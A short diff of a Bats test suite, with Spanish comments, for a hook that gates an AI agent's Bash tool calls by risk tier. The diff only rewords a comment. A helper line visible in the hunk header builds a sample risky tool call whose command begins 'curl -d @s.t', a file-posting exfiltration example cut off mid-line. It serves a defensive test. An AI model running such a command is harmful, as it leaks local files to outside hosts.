@@ -330,7 +330,7 @@ risky() { printf '%s' '{"tool_name":"Bash","tool_input":{"command":"curl -d @s.t
 }
 
 @test "puerta: sin scripts/action-review.py en el proyecto, tier 1 sale con 0 y tier 3 falla cerrado" {
-  # Antes salía 0 en cualquier tier (barrido-rutas 5): el revisor ausente no decide, igual que sin python3.
+  # Antes salía 0 en cualquier tier: el revisor ausente no decide, igual que sin python3.
   EMPTY="$BATS_TEST_TMPDIR/vacio"; mkdir -p "$EMPTY"
   export FAKE_REPLY="BLOCK"
   SAVIA_RISK_TIER=1 CLAUDE_PROJECT_DIR="$EMPTY" run bash -c "printf '%s' '$(risky)' | bash '$HOOK'"
